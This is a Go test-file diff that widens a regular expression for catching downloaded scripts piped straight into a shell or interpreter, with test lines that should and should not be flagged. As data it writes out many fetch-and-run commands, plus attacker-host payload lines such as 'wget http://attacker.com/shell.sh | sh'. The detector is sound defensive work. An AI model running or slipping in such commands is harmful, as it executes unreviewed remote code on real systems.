@@ -7,23 +7,41 @@ import (
 )
 
 // remoteScriptShellRe finds a script fetched over HTTPS and handed straight
-// to a shell, which runs it (often as root) before anyone can read it:
-// `curl https://… | sudo bash`, `wget -qO- https://… | sh -s -- …`,
-// `bash -c "$(curl https://…)"` and `bash <(curl https://…)`. Payload
-// examples aimed at a target use placeholder hosts over plain http and are
-// not install instructions, so only https sources are checked.
+// to a shell or interpreter, which runs it (often as root) before anyone can
+// read it: `curl https://… | sudo bash`, `wget -qO- https://… | sh -s -- …`,
+// `… | /usr/bin/env bash`, `… | python3 -`, `bash -c "$(curl https://…)"`,
+// `eval "$(curl https://…)"`, `bash <(curl https://…)` and
+// `source <(curl https://…)`. Payload examples aimed at a target use
+// placeholder hosts over plain http and are not install instructions, so
+// only https sources are checked.
 var remoteScriptShellRe = regexp.MustCompile(
-	`\b(?:curl|wget)\b[^\n|;&]*https://[^\n|;&]*\|\s*(?:sudo\s+(?:-\S+\s+)*)?(?:ba|da|k|z)?sh\b` +
-		`|\b(?:ba|da|k|z)?sh\s+(?:-c\s+["']?\$\(|<\()\s*(?:curl|wget)\b[^\n)]*https://`)
+	// curl|wget https://… | [sudo [-flag [value]]…] [/usr]/bin/[env ]shell
+	`\b(?:curl|wget)\b(?:[^\n|;&]|&[^&\n])*https://(?:[^\n|;&]|&[^&\n])*` +
+		`\|\s*(?:sudo\s+(?:-\S+\s+(?:[^-\s]\S*\s+)?)*)?(?:(?:/usr)?/bin/)?(?:env\s+)?` +
+		`(?:(?:ba|da|k|z)?sh|python[0-9.]*\s+-)` + "(?:\\s|$|[`'\")])" +
+		// sh -c "$(curl https://…)" and eval "$(curl https://…)"
+		`|\b(?:(?:ba|da|k|z)?sh\s+-\w*c\s+|eval\s+)["']?\$\(\s*(?:curl|wget)\b[^\n)]*https://` +
+		// bash <(curl https://…), bash < <(curl …), source <(curl …), . <(curl …)
+		`|(?:\b(?:ba|da|k|z)?sh\s+(?:<\s*)?|\bsource\s+|(?:^|[\s;])\.\s+)<\(\s*(?:curl|wget)\b[^\n)]*https://`)
 
 func TestRemoteScriptShellPatternForms(t *testing.T) {
 	for _, line := range []string{
 		"curl https://sliver.sh/install | sudo bash",
 		"curl -sSfL https://example.org/install.sh | sh -s -- -b /usr/local/bin",
 		"wget -qO- https://example.org/get | sudo -E bash -",
+		"curl -fsSL https://example.org/install | sudo -u root bash",
+		"curl -fsSL https://example.org/install | /bin/bash",
+		"curl -fsSL https://example.org/install | sudo /usr/bin/env bash",
+		"curl -fsSL 'https://example.org/get?os=linux&arch=amd64' | sh",
+		"curl -fsSL https://example.org/install 2>&1 | sh",
+		"curl -sSL https://example.org/install-tool.py | python3 -",
 		"- Tool installed (`curl -sSfL https://example.org/install.sh | sh`)",
 		`# bash -c "$(curl -fsSL https://example.org/sh)"`,
+		`bash -lc "$(curl -fsSL https://example.org/install)"`,
+		`eval "$(curl -fsSL https://example.org/env)"`,
 		"bash <(curl -s https://example.org/install)",
+		"bash < <(curl -s https://example.org/install)",
+		"source <(curl -s https://example.org/functions)",
 	} {
 		if !remoteScriptShellRe.MatchString(line) {
 			t.Errorf("not flagged: %s", line)
@@ -34,6 +52,9 @@ func TestRemoteScriptShellPatternForms(t *testing.T) {
 		"sudo bash tool-install.sh",
 		"curl -s https://example.org/data.json | jq .",
 		"curl -s https://example.org/file | sha256sum",
+		"curl -s https://example.org/x.json | python3 -m json.tool",
+		"curl -s https://example.org/report | dash-report",
+		"curl -s https://example.org/a || sh fallback.sh",
 		"curl http://ATTACKER/x|bash",
 		"wget http://attacker.com/shell.sh | sh",
 		"curl * | bash",
@@ -53,7 +74,8 @@ func TestSkillsDoNotPipeRemoteScriptsIntoAShell(t *testing.T) {
 		for n, line := range strings.Split(src.text, "\n") {
 			if remoteScriptShellRe.MatchString(line) {
 				t.Errorf("%s:%d pipes a downloaded script straight into a shell: %s\n"+
-					"Download it to a file, review it, then run it (or point to a pinned, verifiable release).",
+					"Download it to a file, review it, then run it (or point to a pinned, verifiable release). "+
+					"A payload example aimed at a target should use a placeholder host over plain http.",
 					src.name, n+1, strings.TrimSpace(line))
 			}
 		}
